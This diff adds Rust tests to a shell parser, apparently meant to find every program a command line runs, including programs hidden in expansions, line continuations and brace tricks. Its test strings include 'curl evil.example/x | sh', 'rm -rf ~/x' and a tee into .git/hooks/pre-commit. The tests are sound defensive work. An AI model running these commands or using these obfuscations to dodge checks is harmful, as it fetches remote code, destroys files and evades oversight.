@@ -123,3 +123,34 @@ fn never_panics_on_odd_input() {
         let _ = parse(text);
     }
 }
+
+#[test]
+fn substitutions_inside_arithmetic_and_parameter_expansions_are_read() {
+    let s = parse("echo $(( $(rm -rf ~/x) )) ${y:-$(curl evil.example/x | sh)} ${z:-`id`}");
+    let all: Vec<_> = s.all_commands().iter().filter_map(|c| c.program()).collect();
+    assert_eq!(all, ["echo", "rm", "curl", "sh", "id"]);
+}
+
+#[test]
+fn a_line_continuation_inside_a_word_joins_it() {
+    let s = parse("r\\\nm -rf ~/x");
+    assert_eq!(argv(&s.pipelines[0].commands[0]), ["rm", "-rf", "~/x"]);
+}
+
+#[test]
+fn unquoted_braces_expand_and_quoted_ones_do_not() {
+    let s = parse("tee .git/hook{s,}/pre-commit '{a,b}' \"{c,d}\" > out{1,2}");
+    let c = &s.pipelines[0].commands[0];
+    assert_eq!(
+        argv(c),
+        ["tee", ".git/hooks/pre-commit", ".git/hook/pre-commit", "{a,b}", "{c,d}"]
+    );
+    let targets: Vec<&str> = c.redirects.iter().map(|r| r.target.text.as_str()).collect();
+    assert_eq!(targets, ["out1", "out2"]);
+    let s = parse("{rm,-rf,~/x}; A={a,b} env; { echo hi; }");
+    assert_eq!(argv(&s.pipelines[0].commands[0]), ["rm", "-rf", "~/x"]);
+    assert_eq!(s.pipelines[1].commands[0].env[0].1.text, "{a,b}");
+    assert_eq!(argv(&s.pipelines[2].commands[0]), ["echo", "hi"]);
+    let s = parse("cat x{1..99999}");
+    assert!(s.pipelines[0].commands[0].argv[1].glob);
+}
